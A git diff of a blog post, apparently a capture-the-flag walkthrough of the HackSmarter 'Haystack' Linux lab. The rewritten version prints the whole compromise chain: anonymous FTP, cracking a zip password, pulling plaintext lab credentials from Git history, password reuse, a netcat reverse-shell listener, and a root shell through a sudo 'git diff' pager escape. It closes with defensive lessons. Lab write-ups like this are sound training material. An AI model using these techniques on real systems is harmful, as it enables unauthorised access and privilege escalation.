@@ -1,261 +1,275 @@
 ---
 layout: post
-title: "Challenge Lab: Haystack (Medium) - Haystack"
-author:  Suraj Sharma (sudosuraj)
-date:  2026-12-01
-categories:  [writeups]
-tags:  [Linux, HackSmarter, OSCP+]
+title: "HackSmarter: Haystack (Medium) - Walkthrough"
+author: Suraj Sharma (sudosuraj)
+date: 2026-12-01
+categories: [writeups]
+tags: [Linux, HackSmarter, OSCP+, Privilege Escalation]
 image:
   path: /assets/img/headers/hacksmarter-haystack.png
-  alt: hacksmarter-haystack
+  alt: HackSmarter Haystack
 ---
-
+`
 # About
-This lab is a hosted version of the OSCP-LK set. OSCP-LK is a set of machines in the style of the PEN 200 labs and exam to help you sharpen your enumeration, creative thinking and exploitation techniques. The machines were designed to be truly "OSCP like" even more than some machines in OSCP like lists.
-Because the nature of this lab is OSCP prep, it is not strictly focused on realism... but all the techniques are applicable to real-world pentesting.
-There may be unintended kernel exploits. Those aren't the intended path.
-Play here: [HackSmarter Haystack](https://www.hacksmarter.org/courses/1574ceb8-4d9a-4177-8b4d-7a398e369552)
-# Recon
 
-## Nmap
+Haystack is a Linux challenge lab from HackSmarter and is part of their OSCP-like collection. The machine is designed to test common OSCP skills, including network enumeration, credential discovery, source-code review, lateral movement, and privilege escalation.
 
-![alt text](/assets/img/posts/haystack/image-5.png)
+The intended path does not rely on an unplanned kernel exploit. Instead, it rewards careful enumeration and following credentials across different services.
 
+You can play the lab here: [HackSmarter Haystack](https://www.hacksmarter.org/courses/1574ceb8-4d9a-4177-8b4d-7a398e369552)
+
+# Reconnaissance
+
+I started by checking for live services with RustScan, then used Nmap for service and script enumeration.
+
+```bash
+rustscan -a 10.0.31.196 -- -sC -sV -oN nmap.txt
 ```
-# Nmap 7.95 scan initiated Tue Dec  1 12:08:24 2026 as: /usr/lib/nmap/nmap --privileged -vvv -p 21,22,80,110,143,993,995 -4 -sCV -oN nmap.txt 10.0.31.196
-Warning: Hit PCRE_ERROR_MATCHLIMIT when probing for service http with the regex '^HTTP/1\.1 \d\d\d (?:[^\r\n]*\r\n(?!\r\n))*?.*\r\nServer: Virata-EmWeb/R([\d_]+)\r\nContent-Type: text/html; ?charset=UTF-8\r\nExpires: .*<title>HP (Color |)LaserJet ([\w._ -]+)&nbsp;&nbsp;&nbsp;'
-Nmap scan report for 10.0.31.196
-Host is up, received echo-reply ttl 62 (0.21s latency).
-Scanned at 2026-12-01 12:08:25 IST for 17s
 
-PORT    STATE SERVICE  REASON         VERSION
-21/tcp  open  ftp      syn-ack ttl 62 vsftpd 3.0.5
-| ftp-anon: Anonymous FTP login allowed (FTP code 230)
-| -rw-rw-r--    1 1000     1000        73761 May 24  2026 app.zip
-| -rw-r--r--    1 0        0           15562 May 24  2026 backup.sh
-| -rwxrw-r--    1 1000     1000       489837 May 24  2026 blog.zip
-| -rw-r--r--    1 1000     1000        99219 May 24  2026 joomla.sql
-|_-rwxrw-r--    1 1000     1000        12444 May 24  2026 terraform.zip
-| ftp-syst:
-|   STAT:
-| FTP server status:
-|      Connected to ::ffff:10.0.0.247
-|      Logged in as ftp
-|      TYPE: ASCII
-|      No session bandwidth limit
-|      Session timeout in seconds is 300
-|      Control connection is plain text
-|      Data connections will be plain text
-|      At session startup, client count was 1
-|      vsFTPd 3.0.5 - secure, fast, stable
-|_End of status
-22/tcp  open  ssh      syn-ack ttl 62 OpenSSH 10.2p1 Ubuntu 2ubuntu3.2 (Ubuntu Linux; protocol 2.0)
-80/tcp  open  http     syn-ack ttl 62 Apache httpd 2.4.66 ((Ubuntu))
-|_http-server-header: Apache/2.4.66 (Ubuntu)
-| http-methods:
-|_  Supported Methods: GET POST OPTIONS HEAD
-|_http-title: In The Haystack
-110/tcp open  pop3     syn-ack ttl 62 Dovecot pop3d
-|_ssl-date: TLS randomness does not represent time
-| ssl-cert: Subject: commonName=lk-linux2
-| Subject Alternative Name: DNS:lk-linux2
-| Issuer: commonName=lk-linux2
-| Public Key type: rsa
-| Public Key bits: 2048
-| Signature Algorithm: sha256WithRSAEncryption
-| Not valid before: 2026-05-24T03:57:58
-| Not valid after:  2036-05-21T03:57:58
-| MD5:   a641:c928:229f:0a5e:7250:e811:bb3e:884e
-| SHA-1: 6b1a:6337:dc42:037c:48b5:1cae:7732:c2d6:3980:e890
-| -----BEGIN CERTIFICATE-----
-| MIIC+DCCAeCgAwIBAgIUcNcCiiGh9IQIdGEPpEcxn3uiCKcwDQYJKoZIhvcNAQEL
-| BQAwFDESMBAGA1UEAwwJbGstbGludXgyMB4XDTI2MDUyNDAzNTc1OFoXDTM2MDUy
-| MTAzNTc1OFowFDESMBAGA1UEAwwJbGstbGludXgyMIIBIjANBgkqhkiG9w0BAQEF
-| AAOCAQ8AMIIBCgKCAQEA/OFm3KYHQmc6VxorTVWzgA7ed1ZFUtLlQGeeAb2eLQty
-| zd6bR3SQ3OyVJ3u+FXfNuFrUvMLTIJQitfnZSOx63Ldx9MHC8hjZx6MkQa+yYsKJ
-| 5BzUpuZ6UYwLhx0/ZWs6lD61i/zyHk+RF7+qcCqb3g+ZPU+bBTJ3s4jUgQLY0DFe
-| 44jwktw/F2HDK5/iiKVknzVmAWMBWPgUQDsbVdrGqeAa/t+Rgdk3DA5dYdAykSRp
-| /3pBYyOzoemkNYhu+CBUDIzAukiD1RkAcJwQM37bFBdW1xWTHp4LLYB1xTrlKcPX
-| IjALMSGnO5TgHYJ4lCWpoUsbpl+PbYwZOI/uSzINfQIDAQABo0IwQDAJBgNVHRME
-| AjAAMBQGA1UdEQQNMAuCCWxrLWxpbnV4MjAdBgNVHQ4EFgQUsySrB1NVV6twazMG
-| xuogd05PvxcwDQYJKoZIhvcNAQELBQADggEBAO7v4DNWiZynWdh84Upobr9+hFH/
-| Pcwc0bmMsG8WAW16vVeFPJLmWe7PTdaP4OJ7ylJyLQz61JHwsVlXi9hsa0j1gX+E
-| RObeE5ajuYypv4F7mcF21Zi+0XE5cKoF8ZvmBHXtPzWpwLOPSOKCq7rF5fjCPpNp
-| QXpLOCXLlZ8jnpY0c8SpYY8k8gCinUgRvbtCRZ9RuYcNd7e17+mnimYYbf3aJ6fZ
-| G5JPKoN/XiKe0PN3AIdgpaDEHouyWVt5jNHg3QszSTseEyBiMA1CFcbSTiMPj0j+
-| JWk8+1SAWZXFL/lMhKdEcIVa85MFpP5DdTDcY+SGawZMO8YddWIleoYHQ0c=
-|_-----END CERTIFICATE-----
-|_pop3-capabilities: RESP-CODES SASL STLS UIDL CAPA AUTH-RESP-CODE TOP PIPELINING
-143/tcp open  imap     syn-ack ttl 62 Dovecot imapd
-|_imap-capabilities: ID OK STARTTLS IDLE more have IMAP4rev1 Pre-login post-login LOGIN-REFERRALS listed ENABLE LOGINDISABLEDA0001 capabilities SASL-IR LITERAL+
-|_ssl-date: TLS randomness does not represent time
-| ssl-cert: Subject: commonName=lk-linux2
-| Subject Alternative Name: DNS:lk-linux2
-| Issuer: commonName=lk-linux2
-| Public Key type: rsa
-| Public Key bits: 2048
-| Signature Algorithm: sha256WithRSAEncryption
-| Not valid before: 2026-05-24T03:57:58
-| Not valid after:  2036-05-21T03:57:58
-| MD5:   a641:c928:229f:0a5e:7250:e811:bb3e:884e
-| SHA-1: 6b1a:6337:dc42:037c:48b5:1cae:7732:c2d6:3980:e890
-| -----BEGIN CERTIFICATE-----
-| MIIC+DCCAeCgAwIBAgIUcNcCiiGh9IQIdGEPpEcxn3uiCKcwDQYJKoZIhvcNAQEL
-| BQAwFDESMBAGA1UEAwwJbGstbGludXgyMB4XDTI2MDUyNDAzNTc1OFoXDTM2MDUy
-| MTAzNTc1OFowFDESMBAGA1UEAwwJbGstbGludXgyMIIBIjANBgkqhkiG9w0BAQEF
-| AAOCAQ8AMIIBCgKCAQEA/OFm3KYHQmc6VxorTVWzgA7ed1ZFUtLlQGeeAb2eLQty
-| zd6bR3SQ3OyVJ3u+FXfNuFrUvMLTIJQitfnZSOx63Ldx9MHC8hjZx6MkQa+yYsKJ
-| 5BzUpuZ6UYwLhx0/ZWs6lD61i/zyHk+RF7+qcCqb3g+ZPU+bBTJ3s4jUgQLY0DFe
-| 44jwktw/F2HDK5/iiKVknzVmAWMBWPgUQDsbVdrGqeAa/t+Rgdk3DA5dYdAykSRp
-| /3pBYyOzoemkNYhu+CBUDIzAukiD1RkAcJwQM37bFBdW1xWTHp4LLYB1xTrlKcPX
-| IjALMSGnO5TgHYJ4lCWpoUsbpl+PbYwZOI/uSzINfQIDAQABo0IwQDAJBgNVHRME
-| AjAAMBQGA1UdEQQNMAuCCWxrLWxpbnV4MjAdBgNVHQ4EFgQUsySrB1NVV6twazMG
-| xuogd05PvxcwDQYJKoZIhvcNAQELBQADggEBAO7v4DNWiZynWdh84Upobr9+hFH/
-| Pcwc0bmMsG8WAW16vVeFPJLmWe7PTdaP4OJ7ylJyLQz61JHwsVlXi9hsa0j1gX+E
-| RObeE5ajuYypv4F7mcF21Zi+0XE5cKoF8ZvmBHXtPzWpwLOPSOKCq7rF5fjCPpNp
-| QXpLOCXLlZ8jnpY0c8SpYY8k8gCinUgRvbtCRZ9RuYcNd7e17+mnimYYbf3aJ6fZ
-| G5JPKoN/XiKe0PN3AIdgpaDEHouyWVt5jNHg3QszSTseEyBiMA1CFcbSTiMPj0j+
-| JWk8+1SAWZXFL/lMhKdEcIVa85MFpP5DdTDcY+SGawZMO8YddWIleoYHQ0c=
-|_-----END CERTIFICATE-----
-993/tcp open  ssl/imap syn-ack ttl 62 Dovecot imapd
-| ssl-cert: Subject: commonName=lk-linux2
-| Subject Alternative Name: DNS:lk-linux2
-| Issuer: commonName=lk-linux2
-| Public Key type: rsa
-| Public Key bits: 2048
-| Signature Algorithm: sha256WithRSAEncryption
-| Not valid before: 2026-05-24T03:57:58
-| Not valid after:  2036-05-21T03:57:58
-| MD5:   a641:c928:229f:0a5e:7250:e811:bb3e:884e
-| SHA-1: 6b1a:6337:dc42:037c:48b5:1cae:7732:c2d6:3980:e890
-| -----BEGIN CERTIFICATE-----
-| MIIC+DCCAeCgAwIBAgIUcNcCiiGh9IQIdGEPpEcxn3uiCKcwDQYJKoZIhvcNAQEL
-| BQAwFDESMBAGA1UEAwwJbGstbGludXgyMB4XDTI2MDUyNDAzNTc1OFoXDTM2MDUy
-| MTAzNTc1OFowFDESMBAGA1UEAwwJbGstbGludXgyMIIBIjANBgkqhkiG9w0BAQEF
-| AAOCAQ8AMIIBCgKCAQEA/OFm3KYHQmc6VxorTVWzgA7ed1ZFUtLlQGeeAb2eLQty
-| zd6bR3SQ3OyVJ3u+FXfNuFrUvMLTIJQitfnZSOx63Ldx9MHC8hjZx6MkQa+yYsKJ
-| 5BzUpuZ6UYwLhx0/ZWs6lD61i/zyHk+RF7+qcCqb3g+ZPU+bBTJ3s4jUgQLY0DFe
-| 44jwktw/F2HDK5/iiKVknzVmAWMBWPgUQDsbVdrGqeAa/t+Rgdk3DA5dYdAykSRp
-| /3pBYyOzoemkNYhu+CBUDIzAukiD1RkAcJwQM37bFBdW1xWTHp4LLYB1xTrlKcPX
-| IjALMSGnO5TgHYJ4lCWpoUsbpl+PbYwZOI/uSzINfQIDAQABo0IwQDAJBgNVHRME
-| AjAAMBQGA1UdEQQNMAuCCWxrLWxpbnV4MjAdBgNVHQ4EFgQUsySrB1NVV6twazMG
-| xuogd05PvxcwDQYJKoZIhvcNAQELBQADggEBAO7v4DNWiZynWdh84Upobr9+hFH/
-| Pcwc0bmMsG8WAW16vVeFPJLmWe7PTdaP4OJ7ylJyLQz61JHwsVlXi9hsa0j1gX+E
-| RObeE5ajuYypv4F7mcF21Zi+0XE5cKoF8ZvmBHXtPzWpwLOPSOKCq7rF5fjCPpNp
-| QXpLOCXLlZ8jnpY0c8SpYY8k8gCinUgRvbtCRZ9RuYcNd7e17+mnimYYbf3aJ6fZ
-| G5JPKoN/XiKe0PN3AIdgpaDEHouyWVt5jNHg3QszSTseEyBiMA1CFcbSTiMPj0j+
-| JWk8+1SAWZXFL/lMhKdEcIVa85MFpP5DdTDcY+SGawZMO8YddWIleoYHQ0c=
-|_-----END CERTIFICATE-----
-|_imap-capabilities: ID OK IDLE more have IMAP4rev1 Pre-login post-login LITERAL+ listed ENABLE LOGIN-REFERRALS capabilities SASL-IR AUTH=PLAINA0001
-|_ssl-date: TLS randomness does not represent time
-995/tcp open  ssl/pop3 syn-ack ttl 62 Dovecot pop3d
-|_ssl-date: TLS randomness does not represent time
-|_pop3-capabilities: RESP-CODES SASL(PLAIN) USER UIDL CAPA AUTH-RESP-CODE TOP PIPELINING
-| ssl-cert: Subject: commonName=lk-linux2
-| Subject Alternative Name: DNS:lk-linux2
-| Issuer: commonName=lk-linux2
-| Public Key type: rsa
-| Public Key bits: 2048
-| Signature Algorithm: sha256WithRSAEncryption
-| Not valid before: 2026-05-24T03:57:58
-| Not valid after:  2036-05-21T03:57:58
-| MD5:   a641:c928:229f:0a5e:7250:e811:bb3e:884e
-| SHA-1: 6b1a:6337:dc42:037c:48b5:1cae:7732:c2d6:3980:e890
-| -----BEGIN CERTIFICATE-----
-| MIIC+DCCAeCgAwIBAgIUcNcCiiGh9IQIdGEPpEcxn3uiCKcwDQYJKoZIhvcNAQEL
-| BQAwFDESMBAGA1UEAwwJbGstbGludXgyMB4XDTI2MDUyNDAzNTc1OFoXDTM2MDUy
-| MTAzNTc1OFowFDESMBAGA1UEAwwJbGstbGludXgyMIIBIjANBgkqhkiG9w0BAQEF
-| AAOCAQ8AMIIBCgKCAQEA/OFm3KYHQmc6VxorTVWzgA7ed1ZFUtLlQGeeAb2eLQty
-| zd6bR3SQ3OyVJ3u+FXfNuFrUvMLTIJQitfnZSOx63Ldx9MHC8hjZx6MkQa+yYsKJ
-| 5BzUpuZ6UYwLhx0/ZWs6lD61i/zyHk+RF7+qcCqb3g+ZPU+bBTJ3s4jUgQLY0DFe
-| 44jwktw/F2HDK5/iiKVknzVmAWMBWPgUQDsbVdrGqeAa/t+Rgdk3DA5dYdAykSRp
-| /3pBYyOzoemkNYhu+CBUDIzAukiD1RkAcJwQM37bFBdW1xWTHp4LLYB1xTrlKcPX
-| IjALMSGnO5TgHYJ4lCWpoUsbpl+PbYwZOI/uSzINfQIDAQABo0IwQDAJBgNVHRME
-| AjAAMBQGA1UdEQQNMAuCCWxrLWxpbnV4MjAdBgNVHQ4EFgQUsySrB1NVV6twazMG
-| xuogd05PvxcwDQYJKoZIhvcNAQELBQADggEBAO7v4DNWiZynWdh84Upobr9+hFH/
-| Pcwc0bmMsG8WAW16vVeFPJLmWe7PTdaP4OJ7ylJyLQz61JHwsVlXi9hsa0j1gX+E
-| RObeE5ajuYypv4F7mcF21Zi+0XE5cKoF8ZvmBHXtPzWpwLOPSOKCq7rF5fjCPpNp
-| QXpLOCXLlZ8jnpY0c8SpYY8k8gCinUgRvbtCRZ9RuYcNd7e17+mnimYYbf3aJ6fZ
-| G5JPKoN/XiKe0PN3AIdgpaDEHouyWVt5jNHg3QszSTseEyBiMA1CFcbSTiMPj0j+
-| JWk8+1SAWZXFL/lMhKdEcIVa85MFpP5DdTDcY+SGawZMO8YddWIleoYHQ0c=
-|_-----END CERTIFICATE-----
-Service Info: OSs: Unix, Linux; CPE: cpe:/o:linux:linux_kernel
+![RustScan results](/assets/img/posts/haystack/image-5.png)
 
-Read data files from: /usr/share/nmap
-Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
-# Nmap done at Tue Dec  1 12:08:42 2026 -- 1 IP address (1 host up) scanned in 18.13 seconds
+The scan showed the following open ports:
+
+```text
+21/tcp   open  FTP       vsftpd 3.0.5
+22/tcp   open  SSH       OpenSSH 10.2p1
+80/tcp   open  HTTP      Apache 2.4.66
+110/tcp  open  POP3      Dovecot
+143/tcp  open  IMAP      Dovecot
+993/tcp  open  IMAPS     Dovecot
+995/tcp  open  POP3S     Dovecot
 ```
-Here is list of open ports:
 
+The host provides several likely entry points: anonymous FTP, a web application, SSH, and an exposed mail stack. I began with FTP because it exposed downloadable files without authentication.
 
-| Port | Service | Version/Info |
-| -------- | -------- | -------- |
-| 21  | FTP  | vsftpd 3.0.5  |
-| 22 | SSH  | OpenSSH 10.2p1 Ubuntu 2ubuntu3.2  |
-| 80 | HTTP | Apache httpd 2.4.66 |
-| 143, 993 | IMAP, IMPAP/SSL | Dovecot impad |
-| 110,995  | POP3, POP3/SSL | Dovecot pop3d |
+## FTP Enumeration
 
+Anonymous login was enabled.
 
-### FTP
-1. Anonoymous login allowed:
-```
+```bash
 ftp 10.0.31.196
-Connected to 10.0.31.196.
-220 (vsFTPd 3.0.5)
-Name (10.0.31.196:kali): anonymous
-331 Please specify the password.
-Password:
-230 Login successful.
-Remote system type is UNIX.
-Using binary mode to transfer files.
-ftp> ls
-229 Entering Extended Passive Mode (|||32227|)
-150 Here comes the directory listing.
--rw-rw-r--    1 1000     1000        73761 May 24  2026 app.zip
--rw-r--r--    1 0        0           15562 May 24  2026 backup.sh
--rwxrw-r--    1 1000     1000       489837 May 24  2026 blog.zip
--rw-r--r--    1 1000     1000        99219 May 24  2026 joomla.sql
--rwxrw-r--    1 1000     1000        12444 May 24  2026 terraform.zip
-226 Directory send OK.
-ftp>
 ```
 
+The FTP directory contained a number of application and backup files:
 
+```text
+app.zip
+backup.sh
+blog.zip
+joomla.sql
+terraform.zip
 ```
- file app.zip
+
+I downloaded `app.zip` and checked its type.
+
+```bash
+ftp 10.0.31.196
+cd /
+get app.zip
+exit
+
+file app.zip
 app.zip: Zip archive data, at least v5.1 to extract, compression method=AES Encrypted
 ```
 
-```
- zip2john app.zip > hash
-```
+The archive is encrypted, so the next step was to convert it into a format John the Ripper can process.
 
-
-![alt text](/assets/img/posts/haystack/image-6.png)
-
-![alt text](/assets/img/posts/haystack/image-7.png)
-
-```
-# Environment variables required to connect the app with your Neo4j database
-NEO4J_URI=10.0.0.1
-NEO4J_USER=
-NEO4J_PASSWORD=
+```bash
+zip2john app.zip > app.hash
+john --wordlist=/usr/share/wordlists/rockyou.txt app.hash
 ```
 
-![alt text](/assets/img/posts/haystack/image-8.png)
+![Cracking the app.zip password](/assets/img/posts/haystack/image-6.png)
 
-As we can see, the .gitignore is added after initial commit.
+After obtaining the archive password, I extracted and enumerated the project.
 
-![alt text](/assets/img/posts/haystack/image-9.png)
-
-![alt text](/assets/img/posts/haystack/image-10.png)
-
+```bash
+7z x app.zip
+cd app
+ls -la
 ```
+
+![Contents of the extracted application](/assets/img/posts/haystack/image-7.png)
+
+## Source Code and Git Review
+
+The extracted archive contained a React-style application along with its local environment file and Git repository.
+
+The Git log showed two commits:
+
+```text
+f89b4ad - TODO: add a .gitignore
+ee7e8b5 - initial commit
+```
+
+This is an important pattern to recognize. Even if a secret is removed from the latest commit, it may remain in Git history.
+
+```bash
+git log
+git checkout ee7e8b5
+```
+
+I checked out the initial commit first and then removed the generated environment file after an overwrite conflict.
+
+```bash
+git checkout ee7e8b5
+rm -rf .env.local
+git checkout ee7e8b5
+```
+
+![Removing the tracked environment file before checking out an older commit](/assets/img/posts/haystack/image-10.png)
+
+![Git history contains an older commit with secrets](/assets/img/posts/haystack/image-8.png)
+
+After switching to the earlier commit, I inspected the environment file that had been tracked in the initial version.
+
+```bash
 cat .env.local
+```
+
+The file contained database credentials:
+
+```text
 # Environment variables required to connect the app with your Neo4j database
 NEO4J_URI=10.0.0.1
 NEO4J_USER=justin
-NEO4J_PASSWORD=[redacted]
+NEO4J_PASSWORD=ArepasConQueso2026!
 ```
-# Exploit
+
+![Recovering credentials from the earlier Git commit](/assets/img/posts/haystack/image-9.png)
+
+The `.gitignore` was added only in the newest commit, so the credential file was accidentally included in the initial commit and later remained in the repository history.
+
+## Web and SSH Access
+
+I tested the discovered password against the web service and SSH.
+
+```text
+Username: justin
+Password: ArepasConQueso2026!
+```
+
+The credentials successfully authenticated to the web application and to SSH.
+
+I used the web application to enumerate its available functionality and obtain a reverse shell for the `www-data` account.
+
+```bash
+nc -lvnp 4444
+```
+
+On the target, the resulting connection was:
+
+```text
+connect to 10.200.127.169 from 10.0.31.196
+```
+
+The shell started as `www-data`:
+
+```bash
+whoami
+www-data
+
+id
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+```
+
+There was no useful `sudo` path from this account, but enumerating `/home` revealed two local users:
+
+```bash
+www-data@lk-linux2:/home$ ls -la
+drwxr-x--- 3 gilbert gilbert 4096
+drwxr-xr-- 6 justin  justin 4096
+```
+
+Because the database credentials belonged to Justin, I tested password reuse locally with `su`.
+
+```bash
+su justin
+Password: ArepasConQueso2026!
+
+id
+uid=1000(justin) gid=1000(justin) groups=1000(justin),4(adm),100(users)
+```
+
+This successfully moved the shell from `www-data` to `justin`.
+
+# User Access
+
+While continuing enumeration as Justin, I found the password for the next user, Gilbert:
+
+```text
+gilbert password: 1xXOneMoreCachapaXx1
+```
+
+I used SSH to switch to Gilbert directly.
+
+```bash
+ssh gilbert@10.0.31.196
+```
+
+After authenticating, the session was confirmed as Gilbert:
+
+```text
+gilbert@lk-linux2:~$
+```
+
+# Privilege Escalation
+
+The next step was to inspect Gilbert's sudo permissions.
+
+```bash
+sudo -l
+```
+
+The output showed that Gilbert could run a single command as root:
+
+```text
+User gilbert may run the following commands on lk-linux2:
+    (root) /usr/bin/git diff *
+```
+
+At first glance, `/usr/bin/git diff *` appears to allow only a read-only diff. However, Git can start an external pager, and if the pager is interactive, it can provide shell escape options. It may be possible to invoke this behavior through the less pager.
+
+I ran the allowed command and used the less pager escape.
+
+```bash
+sudo /usr/bin/git diff /etc/passwd
+```
+
+The diff output was displayed through the pager. At the `less` prompt, typing `!bash` requested a shell command through the pager:
+
+```text
+!bash
+root@lk-linux2:/home/gilbert#
+```
+
+The shell prompt changed to `root`, and the identity was verified:
+
+```bash
+id
+uid=0(root) gid=0(root) groups=0(root)
+
+cd /root
+ls
+root.txt
+```
+
+This completed the privilege escalation from Gilbert to root.
+
+# Attack Chain Summary
+
+The compromise followed a connected chain of exposed assets, credential reuse, and overly permissive privilege controls:
+
+![alt text](20261202_e33dd9.svg)
+
+# Lessons Learned
+
+- FTP directories should not allow anonymous access to sensitive backups or source archives.
+- ZIP passwords and application secrets do not provide strong protection if a wordlist can recover them.
+- Secrets must be revoked and rotated when they are committed to Git, because deleting a file in a new commit does not remove it from history.
+- `.env` files and local configuration files should never be stored in public repositories or downloadable backups.
+- Password reuse should be prevented across database, web, SSH, and local accounts.
+- Sudo rules should use the exact command arguments required for administration. Allowing a broad Git subcommand can expose pager and editor escapes.
+- Privileged tools that launch external programs should be carefully sandboxed or restricted in `sudoers`.
+
+Signing out.
